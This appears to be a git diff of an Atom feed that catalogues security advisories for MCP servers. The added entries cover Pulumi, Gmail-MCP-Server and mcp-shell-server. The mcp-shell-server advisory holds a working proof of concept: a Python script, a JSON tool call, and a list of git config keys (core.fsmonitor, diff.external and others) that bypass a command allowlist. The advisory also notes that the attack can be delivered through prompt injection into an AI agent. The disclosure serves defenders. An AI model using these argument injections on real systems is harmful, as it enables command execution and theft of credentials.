@@ -5,10 +5,64 @@
   <id>https://github.com/JMartynov/mcp-vulnerabilities/feed.atom</id>
   <link rel="self" href="https://github.com/JMartynov/mcp-vulnerabilities/raw/main/data/feed.atom" />
   <link rel="alternate" href="https://github.com/JMartynov/mcp-vulnerabilities" />
-  <updated>2026-12-25T09:18:00.663Z</updated>
+  <updated>2026-12-29T13:25:16.327Z</updated>
   <author>
     <name>MCP Security Community</name>
   </author>
+  <entry>
+    <id>urn:mcp:vulnerability:CVE-2026-82516</id>
+    <title>[MEDIUM] CVE-2026-82516: Pulumi MCP Server (@pulumi/mcp-server) prior to 0.3.0 contains an argument injection vulnerability in its registry tools</title>
+    <link rel="alternate" href="https://github.com/JMartynov/mcp-vulnerabilities/blob/main/data/vulnerabilities/CVE-2026-82516.json" />
+    <updated>2026-12-29T13:25:16.327Z</updated>
+    <published>2026-12-29T13:25:16.327Z</published>
+    <summary>Pulumi MCP Server (@pulumi/mcp-server) prior to 0.3.0 contains an argument injection vulnerability in its registry tools</summary>
+    <content type="html">&lt;p&gt;&lt;strong&gt;Vulnerability ID:&lt;/strong&gt; CVE-2026-82516&lt;/p&gt;
+&lt;p&gt;&lt;strong&gt;Severity:&lt;/strong&gt; MEDIUM (CVSS 6.5)&lt;/p&gt;
+&lt;p&gt;&lt;strong&gt;Affected Package(s):&lt;/strong&gt; @pulumi/mcp-server&lt;/p&gt;
+&lt;p&gt;&lt;strong&gt;Details:&lt;/strong&gt;&lt;br&gt;Pulumi MCP Server (@pulumi/mcp-server) prior to 0.3.0 contains an argument injection vulnerability in its registry tools, which pass the caller-supplied provider parameter to 'pulumi package get-schema' without a '--' terminator, so a value beginning with '-' is parsed as a command-line option. Attackers who can invoke the registry tools, including unauthenticated remote attackers over the HTTP transport, can inject a single pulumi CLI flag, such as one that writes profiling output to an attacker-chosen path on the server.&lt;/p&gt;
+&lt;p&gt;&lt;strong&gt;References:&lt;/strong&gt;&lt;ul&gt;
+&lt;li&gt;&lt;a href="https://registry.npmjs.org/@pulumi/mcp-server/-/mcp-server-0.3.0.tgz"&gt;https://registry.npmjs.org/@pulumi/mcp-server/-/mcp-server-0.3.0.tgz&lt;/a&gt;&lt;/li&gt;
+&lt;li&gt;&lt;a href="https://www.npmjs.com/package/@pulumi/mcp-server/v/0.3.0"&gt;https://www.npmjs.com/package/@pulumi/mcp-server/v/0.3.0&lt;/a&gt;&lt;/li&gt;
+&lt;li&gt;&lt;a href="https://www.pulumi.com/docs/iac/using-pulumi/mcp-server"&gt;https://www.pulumi.com/docs/iac/using-pulumi/mcp-server&lt;/a&gt;&lt;/li&gt;
+&lt;li&gt;&lt;a href="https://www.vulncheck.com/advisories/pulumi-mcp-server-0.3.0-argument-injection-via-provider-parameter"&gt;https://www.vulncheck.com/advisories/pulumi-mcp-server-0.3.0-argument-injection-via-provider-parameter&lt;/a&gt;&lt;/li&gt;
+&lt;/ul&gt;&lt;/p&gt;</content>
+  </entry>
+  <entry>
+    <id>urn:mcp:vulnerability:CVE-2026-82515</id>
+    <title>[CRITICAL] CVE-2026-82515: Pulumi MCP Server (@pulumi/mcp-server) from 0.1.6 and prior to 0.3.0 contains a missing authentication vulnerability in </title>
+    <link rel="alternate" href="https://github.com/JMartynov/mcp-vulnerabilities/blob/main/data/vulnerabilities/CVE-2026-82515.json" />
+    <updated>2026-12-29T13:24:41.723Z</updated>
+    <published>2026-12-29T13:24:41.723Z</published>
+    <summary>Pulumi MCP Server (@pulumi/mcp-server) from 0.1.6 and prior to 0.3.0 contains a missing authentication vulnerability in </summary>
+    <content type="html">&lt;p&gt;&lt;strong&gt;Vulnerability ID:&lt;/strong&gt; CVE-2026-82515&lt;/p&gt;
+&lt;p&gt;&lt;strong&gt;Severity:&lt;/strong&gt; CRITICAL (CVSS 9.8)&lt;/p&gt;
+&lt;p&gt;&lt;strong&gt;Affected Package(s):&lt;/strong&gt; @pulumi/mcp-server&lt;/p&gt;
+&lt;p&gt;&lt;strong&gt;Details:&lt;/strong&gt;&lt;br&gt;Pulumi MCP Server (@pulumi/mcp-server) from 0.1.6 and prior to 0.3.0 contains a missing authentication vulnerability in its HTTP transport, which binds to all interfaces by default and mints MCP sessions without any credential, combined with registry tools that pass a caller-supplied provider value to 'pulumi package get-schema', which fetches and runs the named provider. Unauthenticated remote attackers can make the server load and execute a provider of their choosing, achieving code execution as the server process with access to the operator's Pulumi access token and cloud credentials.&lt;/p&gt;
+&lt;p&gt;&lt;strong&gt;References:&lt;/strong&gt;&lt;ul&gt;
+&lt;li&gt;&lt;a href="https://registry.npmjs.org/@pulumi/mcp-server/-/mcp-server-0.3.0.tgz"&gt;https://registry.npmjs.org/@pulumi/mcp-server/-/mcp-server-0.3.0.tgz&lt;/a&gt;&lt;/li&gt;
+&lt;li&gt;&lt;a href="https://www.npmjs.com/package/@pulumi/mcp-server/v/0.3.0"&gt;https://www.npmjs.com/package/@pulumi/mcp-server/v/0.3.0&lt;/a&gt;&lt;/li&gt;
+&lt;li&gt;&lt;a href="https://www.pulumi.com/docs/iac/using-pulumi/mcp-server"&gt;https://www.pulumi.com/docs/iac/using-pulumi/mcp-server&lt;/a&gt;&lt;/li&gt;
+&lt;li&gt;&lt;a href="https://www.vulncheck.com/advisories/pulumi-mcp-server-0.3.0-unauthenticated-remote-code-execution-via-http-transport"&gt;https://www.vulncheck.com/advisories/pulumi-mcp-server-0.3.0-unauthenticated-remote-code-execution-via-http-transport&lt;/a&gt;&lt;/li&gt;
+&lt;/ul&gt;&lt;/p&gt;</content>
+  </entry>
+  <entry>
+    <id>urn:mcp:vulnerability:CVE-2026-161558</id>
+    <title>[HIGH] CVE-2026-161558: Gmail-MCP-Server 1.1.10 through 1.1.11 contains a path traversal vulnerability in the download_attachment tool handler t</title>
+    <link rel="alternate" href="https://github.com/ArtyMcLabin/Gmail-MCP-Server/commit/95071e761753defc7d157ed50fab8a70b7eee38c" />
+    <updated>2026-12-29T13:45:27.128Z</updated>
+    <published>2026-12-29T11:30:02.616Z</published>
+    <summary>Gmail-MCP-Server 1.1.10 through 1.1.11 contains a path traversal vulnerability in the download_attachment tool handler t</summary>
+    <content type="html">&lt;p&gt;&lt;strong&gt;Vulnerability ID:&lt;/strong&gt; CVE-2026-161558&lt;/p&gt;
+&lt;p&gt;&lt;strong&gt;Severity:&lt;/strong&gt; HIGH (CVSS 8.8)&lt;/p&gt;
+&lt;p&gt;&lt;strong&gt;Affected Package(s):&lt;/strong&gt; Gmail-MCP-Server&lt;/p&gt;
+&lt;p&gt;&lt;strong&gt;Details:&lt;/strong&gt;&lt;br&gt;Gmail-MCP-Server 1.1.10 through 1.1.11 contains a path traversal vulnerability in the download_attachment tool handler that allows remote attackers to write files outside savePath via unsanitized attachment filenames. Attackers can email victims attachments with ../ sequences in filenames so the AI agent overwrites files like shell startup scripts, leading to code execution.&lt;/p&gt;
+&lt;p&gt;&lt;strong&gt;References:&lt;/strong&gt;&lt;ul&gt;
+&lt;li&gt;&lt;a href="https://github.com/ArtyMcLabin/Gmail-MCP-Server/commit/95071e761753defc7d157ed50fab8a70b7eee38c"&gt;https://github.com/ArtyMcLabin/Gmail-MCP-Server/commit/95071e761753defc7d157ed50fab8a70b7eee38c&lt;/a&gt;&lt;/li&gt;
+&lt;li&gt;&lt;a href="https://github.com/ArtyMcLabin/Gmail-MCP-Server/pull/10"&gt;https://github.com/ArtyMcLabin/Gmail-MCP-Server/pull/10&lt;/a&gt;&lt;/li&gt;
+&lt;li&gt;&lt;a href="https://github.com/GongRzhe/Gmail-MCP-Server/blob/a890d19189bbc1325b8728fab830fc278cfd8804/src/index.ts#L1129-L1165"&gt;https://github.com/GongRzhe/Gmail-MCP-Server/blob/a890d19189bbc1325b8728fab830fc278cfd8804/src/index.ts#L1129-L1165&lt;/a&gt;&lt;/li&gt;
+&lt;li&gt;&lt;a href="https://www.vulncheck.com/advisories/gmail-mcp-server-1.1.10-through-1.1.11-path-traversal-via-download-attachment"&gt;https://www.vulncheck.com/advisories/gmail-mcp-server-1.1.10-through-1.1.11-path-traversal-via-download-attachment&lt;/a&gt;&lt;/li&gt;
+&lt;/ul&gt;&lt;/p&gt;</content>
+  </entry>
   <entry>
     <id>urn:mcp:vulnerability:CVE-2026-159313</id>
     <title>[MEDIUM] CVE-2026-159313: Improper Neutralization of Input During Web Page Generation ('Cross-site Scripting') vulnerability in AtlasAiDev MCP Ser</title>
@@ -437,11 +491,11 @@ As a workaround, only connect to trusted MCP servers, or validate the names of t
     <id>urn:mcp:vulnerability:CVE-2026-150238</id>
     <title>[MEDIUM] CVE-2026-150238: @agent-infra/mcp-server-filesystem through 1.2.29, an MCP filesystem server in the archived ByteDance UI-TARS-desktop pr</title>
     <link rel="alternate" href="https://gist.github.com/dellalibera/7f83e62bca2f217a3a318ad4877a0db7" />
-    <updated>2026-12-17T21:55:10.300Z</updated>
-    <published>2026-12-17T16:18:32.823Z</published>
+    <updated>2026-12-29T13:45:23.913Z</updated>
+    <published>2026-12-17T15:56:09.079Z</published>
     <summary>@agent-infra/mcp-server-filesystem through 1.2.29, an MCP filesystem server in the archived ByteDance UI-TARS-desktop pr</summary>
     <content type="html">&lt;p&gt;&lt;strong&gt;Vulnerability ID:&lt;/strong&gt; CVE-2026-150238&lt;/p&gt;
-&lt;p&gt;&lt;strong&gt;Severity:&lt;/strong&gt; MEDIUM (CVSS 5.1)&lt;/p&gt;
+&lt;p&gt;&lt;strong&gt;Severity:&lt;/strong&gt; MEDIUM (CVSS 6.7)&lt;/p&gt;
 &lt;p&gt;&lt;strong&gt;Affected Package(s):&lt;/strong&gt; @agent-infra/mcp-server-filesystem&lt;/p&gt;
 &lt;p&gt;&lt;strong&gt;Details:&lt;/strong&gt;&lt;br&gt;@agent-infra/mcp-server-filesystem through 1.2.29, an MCP filesystem server in the archived ByteDance UI-TARS-desktop project, contains a path traversal vulnerability in validatePath() that allows MCP clients, including AI agents acting on a chat prompt, to read files outside the configured allowed directories through the read_file tool. The allowed-directory check compares the normalized requested path with String.prototype.startsWith() against each allowed directory without enforcing a path separator boundary, so a sibling directory whose name begins with an allowed directory's name passes validation. For example, with --allowed-directories /home/ubuntu/folder, a read_file request for /home/ubuntu/folder_backup/test_backup.txt, or the relative path folder_backup/test_backup.txt, returns the file contents, while paths outside the shared prefix such as /home/ubuntu/another_folder are correctly denied.&lt;/p&gt;
 &lt;p&gt;&lt;strong&gt;References:&lt;/strong&gt;&lt;ul&gt;
@@ -688,15 +742,207 @@ This vulnerability was patched on 09 October 2026, and no customer action is nee
   <entry>
     <id>urn:mcp:vulnerability:CVE-2026-85735</id>
     <title>[CRITICAL] CVE-2026-85735: mcp-shell-server provides an MCP server for allowlisted shell command execution with argument validation and audit loggi</title>
-    <link rel="alternate" href="https://github.com/tumf/mcp-shell-server/commit/6ea2a686fb46700b2e8ecd0553f85bd69572a1e2" />
-    <updated>2026-12-18T21:29:04.783Z</updated>
+    <link rel="alternate" href="https://github.com/advisories/GHSA-56qh-7rgp-wfgr" />
+    <updated>2026-12-22T19:41:28Z</updated>
     <published>2026-12-11T18:24:21.130Z</published>
     <summary>mcp-shell-server provides an MCP server for allowlisted shell command execution with argument validation and audit loggi</summary>
     <content type="html">&lt;p&gt;&lt;strong&gt;Vulnerability ID:&lt;/strong&gt; CVE-2026-85735&lt;/p&gt;
 &lt;p&gt;&lt;strong&gt;Severity:&lt;/strong&gt; CRITICAL&lt;/p&gt;
-&lt;p&gt;&lt;strong&gt;Affected Package(s):&lt;/strong&gt; unknown&lt;/p&gt;
-&lt;p&gt;&lt;strong&gt;Details:&lt;/strong&gt;&lt;br&gt;mcp-shell-server provides an MCP server for allowlisted shell command execution with argument validation and audit logging. Prior to 1.1.2, the Git-specific policy in src/mcp_shell_server/command_validator.py rejects only selected execution-capable git -c configuration keys, allowing other keys such as core.fsmonitor and diff.external to launch external commands. When git is permitted by ALLOW_COMMANDS or ALLOW_PATTERNS and an attacker can influence shell_execute arguments in a Git working directory, the attacker can use command-scoped Git configuration to bypass the command-name allowlist and execute arbitrary commands with the MCP server process privileges. This issue is fixed in 1.1.2.&lt;/p&gt;
+&lt;p&gt;&lt;strong&gt;Affected Package(s):&lt;/strong&gt; mcp-shell-server, unknown&lt;/p&gt;
+&lt;p&gt;&lt;strong&gt;Details:&lt;/strong&gt;&lt;br&gt;### Summary
+mcp-shell-server runs shell commands for MCP clients and relies on a command allowlist plus per command argument hardening to stay safe. The project explicitly promises that even when git is on the allowlist, it cannot be used to run arbitrary commands. Its SECURITY.md states that default argument hardening rejects "git external aliases such as git -c alias.pwn=!sh -c "touch marker" pwn even when git itself is allowlisted."
+
+That promise is not kept. The validator only inspects three git configuration items (alias.*=!..., core.pager, and core.sshcommand). Git has many other configuration keys that cause it to execute an external command. Because the denylist is incomplete, a client that is allowed to run git can execute any command on the host by passing one of the unfiltered keys through git -c.
+
+This is a command allowlist bypass that results in remote code execution, which is exactly the class of issue the project's SECURITY.md asks to be reported.
+
+### Details
+**Where the boundary lives.** The core executor is solid, and that is worth stating so the fix
+targets the right place. Commands run through `asyncio.create_subprocess_exec` in
+`src/mcp_shell_server/process_manager.py` (`ProcessManager.create_process`, around lines 289 to 326),
+so there is no shell and ordinary metacharacters like `;`, `|`, `$( )`, and backticks are inert.
+Redirection targets are confined to the working directory in
+`src/mcp_shell_server/io_redirection_handler.py` (`_resolve_redirection_path`, lines 68 to 126). The
+child environment is minimal. With those routes closed, the only thing protecting the host is the
+command allowlist and the per command argument policy in
+`src/mcp_shell_server/command_validator.py`.
+
+**The incomplete denylist.** For a few allowlisted programs that can launch other programs, the
+validator tries to reject the dangerous arguments. For `git`, that logic is here:
+
+`src/mcp_shell_server/command_validator.py`, `_is_git_dangerous_config` (lines 101 to 106):
+
+```python
+def _is_git_dangerous_config(self, config_value: str) -&gt; bool:
+    compact = re.sub(r"\s+", "", config_value)
+    return bool(
+        re.search(r"(?i)(?:^|[.\s])alias\.[^=\s]+\s*=\s*!", config_value)
+        or re.search(r"(?i)^core\.(pager|sshcommand)=", compact)
+    )
+```
+
+It is called from `_validate_default_argument_policy` (lines 125 to 161), which pulls the `-c` values
+out with `_git_config_values` (lines 86 to 99):
+
+```python
+if cmd == "git" and any(
+    self._is_git_dangerous_config(config_value)
+    for config_value in self._git_config_values(args)
+):
+    raise ValueError(
+        "Command rejected by default security policy: git command execution config"
+    )
+```
+
+So the ONLY git configuration values that are rejected are `alias.&lt;x&gt;=!...`, `core.pager=`, and
+`core.sshcommand=`. Every other git configuration key whose value git executes as a program is
+accepted and passed straight through to git.
+
+**Keys git executes that are not covered.** Git runs the value of each of these as a command, and
+none are matched by the denylist above:
+
+| Config key | When git runs the value |
+|---|---|
+| `core.fsmonitor` | On index operations such as `git status`, `git add`, `git diff` |
+| `diff.external` | On `git diff` (external diff driver) |
+| `core.editor` | On `git commit`, `git tag`, and similar |
+| `sequence.editor` | On `git rebase -i` |
+| `credential.helper=!cmd` | When git needs credentials |
+| `core.hooksPath` | Points hooks at an attacker chosen directory |
+| `uploadpack.packObjectsHook` | On the server side of a fetch or clone |
+| `gpg.program` / `gpg.openpgp.program` | On signing and verification |
+
+The two cleanest one shot vectors are `core.fsmonitor`, which runs on a plain `git status`, and
+`diff.external`, which runs on `git diff`. Both are confirmed in the PoC below. No shell, no
+redirection, no aliases, and no allowlisted program other than `git` are needed.
+
+**Why this is a bug and not accepted risk.** The project ships a `SECURITY.md` that explicitly
+documents making an allowlisted `git` safe, and the code implements a git specific denylist to that
+end. The control case in the PoC (`core.pager`) is correctly blocked, which proves the intent. Only
+the coverage of the denylist is at fault. A denylist of exec capable git keys cannot be complete,
+because git keeps adding such keys, which is the deeper design issue.
+
+**Affected version and configuration**
+
+- Package `mcp-shell-server`, version `1.1.1` (commit `ec213b5`), the latest release.
+- Execution policy: `ALLOW_COMMANDS=git` (only git is allowlisted). No other setting is required.
+- Working directory: any git repository. If none exists, the same allowlisted `git` can create one.
+
+**Reproduction**
+
+1. Install the affected version:
+
+   ```bash
+   pip install "mcp-shell-server==1.1.1"
+   ```
+&lt;img width="1304" height="966" alt="image" src="https://github.com/user-attachments/assets/c8fea1d6-eca2-4253-b55b-5cab8ee1e72a" /&gt;
+
+2. Create a git working directory:
+
+   ```bash
+   mkdir repo &amp;&amp; cd repo
+   git init -q
+   git config user.email a@b.c &amp;&amp; git config user.name t
+   echo hi &gt; f.txt &amp;&amp; git add f.txt &amp;&amp; git commit -qm init
+   echo more &gt;&gt; f.txt
+   cd ..
+   ```
+&lt;img width="805" height="160" alt="image" src="https://github.com/user-attachments/assets/6eff3286-00a4-4d5b-953e-c63e79cd6bf9" /&gt;
+
+
+3. Set the execution policy to allowlist only git:
+
+   ```bash
+   export ALLOW_COMMANDS=git
+   ```
+&lt;img width="669" height="79" alt="image" src="https://github.com/user-attachments/assets/1a67dab2-e649-44bf-9cd4-bc6de50ea197" /&gt;
+
+4. Save this script as `poc.py`. It drives the same validator and executor the `shell_execute` tool
+   uses:
+
+   ```python
+   # poc.py
+   import asyncio, os
+   from mcp_shell_server.shell_executor import ShellExecutor
+
+   repo = os.path.abspath("repo")           # a git working directory
+   ex = ShellExecutor()
+   def created(name): return os.path.exists(os.path.join(repo, name))
+
+   async def call(argv):
+       return await ex.execute(argv, directory=repo, timeout=15)
+
+   async def main():
+       # Control: core.pager is on the denylist, so this is correctly rejected.
+       r = await call(["git", "-c", "core.pager=touch CONTROL_PAGER", "-p", "status"])
+       print("control core.pager rejected:", r.get("error"))
+
+       # Bypass 1: core.fsmonitor runs on `git status`.
+       await call(["git", "-c", "core.fsmonitor=touch PWNED_FSMONITOR", "status"])
+       print("fsmonitor RCE:", created("PWNED_FSMONITOR"))
+
+       # Bypass 2: diff.external runs on `git diff`.
+       await call(["git", "-c", "diff.external=touch PWNED_DIFF", "diff", "--ext-diff"])
+       print("diff.external RCE:", created("PWNED_DIFF"))
+
+   asyncio.run(main())
+   ```
+&lt;img width="1099" height="562" alt="image" src="https://github.com/user-attachments/assets/8ec30523-ec56-49d1-8bf1-6a600e94dfc9" /&gt;
+
+5. Run it:
+
+   ```bash
+   python3 poc.py
+   ```
+&lt;img width="1073" height="245" alt="image" src="https://github.com/user-attachments/assets/8b2769f9-def5-433b-83c8-2fae27381dad" /&gt;
+
+
+**Expected output**
+
+```
+control core.pager rejected: Command rejected by default security policy: git command execution config
+fsmonitor RCE: True
+diff.external RCE: True
+```
+
+`PWNED_FSMONITOR` and `PWNED_DIFF` are created by the injected command, which proves execution.
+`CONTROL_PAGER` is never created because the control payload is correctly blocked. Confirm on disk:
+
+```bash
+ls repo    # PWNED_FSMONITOR and PWNED_DIFF exist, CONTROL_PAGER does not
+```
+
+**Same payload through the public MCP tool**
+
+The identical `command` argv reproduces through the real `shell_execute` tool:
+
+```json
+{
+  "command": ["git", "-c", "core.fsmonitor=touch PWNED_FSMONITOR", "status"],
+  "directory": "/absolute/path/to/repo"
+}
+```
+
+### Impact
+
+**Type of vulnerability.** Command allowlist bypass leading to remote code execution
+(OS command injection, CWE-78, with an incomplete denylist root cause, CWE-184, and an argument
+injection mechanism, CWE-88). The attacker injects a `git -c` configuration value that git then
+executes as a program, which defeats the allowlist.
+
+**What an attacker can do.** Run any command on the host with the privileges of the MCP server
+process. That means reading, changing, or deleting any data the process can reach, stealing secrets
+and tokens, and pivoting to other systems.
+
+**Who is impacted.** Any deployment of `mcp-shell-server` that includes `git` in `ALLOW_COMMANDS`
+(or matches it through `ALLOW_PATTERNS`), which is a common and reasonable choice for coding and
+DevOps agents that already work inside git repositories. The attacker is anyone who can influence the
+input to the `shell_execute` tool. In a typical agent setup that includes prompt injection delivered
+through repository content, a web page, a file, or a ticket that the model reads and then acts on. If
+the server is exposed over a network transport, any client that can send tool calls can exploit it
+directly. No account or elevated privilege on the server is required.&lt;/p&gt;
 &lt;p&gt;&lt;strong&gt;References:&lt;/strong&gt;&lt;ul&gt;
+&lt;li&gt;&lt;a href="https://github.com/advisories/GHSA-56qh-7rgp-wfgr"&gt;https://github.com/advisories/GHSA-56qh-7rgp-wfgr&lt;/a&gt;&lt;/li&gt;
 &lt;li&gt;&lt;a href="https://github.com/tumf/mcp-shell-server/commit/6ea2a686fb46700b2e8ecd0553f85bd69572a1e2"&gt;https://github.com/tumf/mcp-shell-server/commit/6ea2a686fb46700b2e8ecd0553f85bd69572a1e2&lt;/a&gt;&lt;/li&gt;
 &lt;li&gt;&lt;a href="https://github.com/tumf/mcp-shell-server/releases/tag/v1.1.2"&gt;https://github.com/tumf/mcp-shell-server/releases/tag/v1.1.2&lt;/a&gt;&lt;/li&gt;
 &lt;li&gt;&lt;a href="https://github.com/tumf/mcp-shell-server/security/advisories/GHSA-56qh-7rgp-wfgr"&gt;https://github.com/tumf/mcp-shell-server/security/advisories/GHSA-56qh-7rgp-wfgr&lt;/a&gt;&lt;/li&gt;
@@ -1709,66 +1955,6 @@ To remediate this issue, users should upgrade to version 0.1.10 or later.&lt;/p&
 &lt;p&gt;&lt;strong&gt;Details:&lt;/strong&gt;&lt;br&gt;IBM ContextForge MCP Gateway could allow an authenticated user to conduct server-side request forgery (SSRF) attacks, caused by improper pinning of resolved addresses for user-supplied MCP server URLs. An attacker could exploit this vulnerability to list and invoke tools on internal MCP servers reachable from the gateway.&lt;/p&gt;
 &lt;p&gt;&lt;strong&gt;References:&lt;/strong&gt;&lt;ul&gt;
 &lt;li&gt;&lt;a href="https://www.ibm.com/support/pages/node/7298679"&gt;https://www.ibm.com/support/pages/node/7298679&lt;/a&gt;&lt;/li&gt;
-&lt;/ul&gt;&lt;/p&gt;</content>
-  </entry>
-  <entry>
-    <id>urn:mcp:vulnerability:CVE-2026-137932</id>
-    <title>[HIGH] CVE-2026-137932: Use of an incorrect operator in the MCP server consent check in Language Servers for AWS 1.65.0 before 1.71.0 might allo</title>
-    <link rel="alternate" href="https://github.com/Amazon-Q-Developer/language-servers/releases/tag/v1.71.0" />
-    <updated>2026-12-02T21:18:06.120Z</updated>
-    <published>2026-12-01T20:18:54.610Z</published>
-    <summary>Use of an incorrect operator in the MCP server consent check in Language Servers for AWS 1.65.0 before 1.71.0 might allo</summary>
-    <content type="html">&lt;p&gt;&lt;strong&gt;Vulnerability ID:&lt;/strong&gt; CVE-2026-137932&lt;/p&gt;
-&lt;p&gt;&lt;strong&gt;Severity:&lt;/strong&gt; HIGH (CVSS 7.8)&lt;/p&gt;
-&lt;p&gt;&lt;strong&gt;Affected Package(s):&lt;/strong&gt; unknown&lt;/p&gt;
-&lt;p&gt;&lt;strong&gt;Details:&lt;/strong&gt;&lt;br&gt;Use of an incorrect operator in the MCP server consent check in Language Servers for AWS 1.65.0 before 1.71.0 might allow an actor to execute arbitrary code on a developer's workstation without a new consent prompt via a modified or copied workspace MCP configuration, due to an incomplete fix for CVE-2026-12957.
-
-
-
-This issue was fixed in Language Servers for AWS 1.71.0 (npm @aws/lsp-codewhisperer 0.0.120). To remediate this issue, users should upgrade to Language Servers for AWS 1.71.0 or later (npm @aws/lsp-codewhisperer 0.0.120 or later). Amazon Q Developer IDE plugin users should restart their IDE to receive the latest language server and keep the plugin up to date.&lt;/p&gt;
-&lt;p&gt;&lt;strong&gt;References:&lt;/strong&gt;&lt;ul&gt;
-&lt;li&gt;&lt;a href="https://aws.amazon.com/security/security-bulletins/2026-206-aws"&gt;https://aws.amazon.com/security/security-bulletins/2026-206-aws&lt;/a&gt;&lt;/li&gt;
-&lt;li&gt;&lt;a href="https://github.com/Amazon-Q-Developer/language-servers/releases/tag/v1.71.0"&gt;https://github.com/Amazon-Q-Developer/language-servers/releases/tag/v1.71.0&lt;/a&gt;&lt;/li&gt;
-&lt;li&gt;&lt;a href="https://www.npmjs.com/package/@aws/lsp-codewhisperer/v/0.0.120"&gt;https://www.npmjs.com/package/@aws/lsp-codewhisperer/v/0.0.120&lt;/a&gt;&lt;/li&gt;
-&lt;/ul&gt;&lt;/p&gt;</content>
-  </entry>
-  <entry>
-    <id>urn:mcp:vulnerability:CVE-2026-137931</id>
-    <title>[HIGH] CVE-2026-137931: Incomplete comparison in the MCP server consent check in Language Servers for AWS 1.65.0 before 1.78.0 might allow an ac</title>
-    <link rel="alternate" href="https://github.com/Amazon-Q-Developer/language-servers/releases/tag/v1.78.0" />
-    <updated>2026-12-02T21:18:05.973Z</updated>
-    <published>2026-12-01T20:18:54.457Z</published>
-    <summary>Incomplete comparison in the MCP server consent check in Language Servers for AWS 1.65.0 before 1.78.0 might allow an ac</summary>
-    <content type="html">&lt;p&gt;&lt;strong&gt;Vulnerability ID:&lt;/strong&gt; CVE-2026-137931&lt;/p&gt;
-&lt;p&gt;&lt;strong&gt;Severity:&lt;/strong&gt; HIGH (CVSS 7.8)&lt;/p&gt;
-&lt;p&gt;&lt;strong&gt;Affected Package(s):&lt;/strong&gt; unknown&lt;/p&gt;
-&lt;p&gt;&lt;strong&gt;Details:&lt;/strong&gt;&lt;br&gt;Incomplete comparison in the MCP server consent check in Language Servers for AWS 1.65.0 before 1.78.0 might allow an actor to execute arbitrary code on a developer's workstation without a new consent prompt via a modified workspace MCP configuration, due to an incomplete fix for CVE-2026-12957.
-
-
-
-To remediate this issue, users should upgrade to Language Servers for AWS 1.78.0 or later (npm @aws/lsp-codewhisperer 0.0.127 or later). Amazon Q Developer IDE plugin users should restart their IDE to receive the latest language server and keep the plugin up to date.&lt;/p&gt;
-&lt;p&gt;&lt;strong&gt;References:&lt;/strong&gt;&lt;ul&gt;
-&lt;li&gt;&lt;a href="https://aws.amazon.com/security/security-bulletins/2026-206-aws"&gt;https://aws.amazon.com/security/security-bulletins/2026-206-aws&lt;/a&gt;&lt;/li&gt;
-&lt;li&gt;&lt;a href="https://github.com/Amazon-Q-Developer/language-servers/releases/tag/v1.78.0"&gt;https://github.com/Amazon-Q-Developer/language-servers/releases/tag/v1.78.0&lt;/a&gt;&lt;/li&gt;
-&lt;li&gt;&lt;a href="https://www.npmjs.com/package/@aws/lsp-codewhisperer/v/0.0.127"&gt;https://www.npmjs.com/package/@aws/lsp-codewhisperer/v/0.0.127&lt;/a&gt;&lt;/li&gt;
-&lt;/ul&gt;&lt;/p&gt;</content>
-  </entry>
-  <entry>
-    <id>urn:mcp:vulnerability:CVE-2026-140426</id>
-    <title>[MEDIUM] CVE-2026-140426: Zereight gitlab-mcp 2.1.26 before 3.0.0 contains an authorization bypass vulnerability that allows restricted MCP client</title>
-    <link rel="alternate" href="https://github.com/zereight/gitlab-mcp/blob/v2.3.31/index.ts#L13167-L13299" />
-    <updated>2026-12-04T16:38:28.523Z</updated>
-    <published>2026-12-01T16:18:21.450Z</published>
-    <summary>Zereight gitlab-mcp 2.1.26 before 3.0.0 contains an authorization bypass vulnerability that allows restricted MCP client</summary>
-    <content type="html">&lt;p&gt;&lt;strong&gt;Vulnerability ID:&lt;/strong&gt; CVE-2026-140426&lt;/p&gt;
-&lt;p&gt;&lt;strong&gt;Severity:&lt;/strong&gt; MEDIUM (CVSS 4.3)&lt;/p&gt;
-&lt;p&gt;&lt;strong&gt;Affected Package(s):&lt;/strong&gt; unknown&lt;/p&gt;
-&lt;p&gt;&lt;strong&gt;Details:&lt;/strong&gt;&lt;br&gt;Zereight gitlab-mcp 2.1.26 before 3.0.0 contains an authorization bypass vulnerability that allows restricted MCP clients to escape project allowlists via the get_ci_catalog_resource and list_ci_catalog_resources tools. Attackers can issue GraphQL queries with the server's GitLab token to enumerate instance-wide CI/CD catalog resources and read other projects' metadata, component specifications and README content.&lt;/p&gt;
-&lt;p&gt;&lt;strong&gt;References:&lt;/strong&gt;&lt;ul&gt;
-&lt;li&gt;&lt;a href="https://github.com/zereight/gitlab-mcp/blob/v2.3.31/index.ts#L13167-L13299"&gt;https://github.com/zereight/gitlab-mcp/blob/v2.3.31/index.ts#L13167-L13299&lt;/a&gt;&lt;/li&gt;
-&lt;li&gt;&lt;a href="https://github.com/zereight/gitlab-mcp/commit/1165ed7156f3ddafc00d603c4d3657366f626185"&gt;https://github.com/zereight/gitlab-mcp/commit/1165ed7156f3ddafc00d603c4d3657366f626185&lt;/a&gt;&lt;/li&gt;
-&lt;li&gt;&lt;a href="https://github.com/zereight/gitlab-mcp/releases/tag/v3.0.0"&gt;https://github.com/zereight/gitlab-mcp/releases/tag/v3.0.0&lt;/a&gt;&lt;/li&gt;
-&lt;li&gt;&lt;a href="https://www.vulncheck.com/advisories/zereight-gitlab-mcp-2.1.26-before-3.0.0-project-allowlist-bypass-via-ci-cd-catalog-tools"&gt;https://www.vulncheck.com/advisories/zereight-gitlab-mcp-2.1.26-before-3.0.0-project-allowlist-bypass-via-ci-cd-catalog-tools&lt;/a&gt;&lt;/li&gt;
 &lt;/ul&gt;&lt;/p&gt;</content>
   </entry>
 </feed>
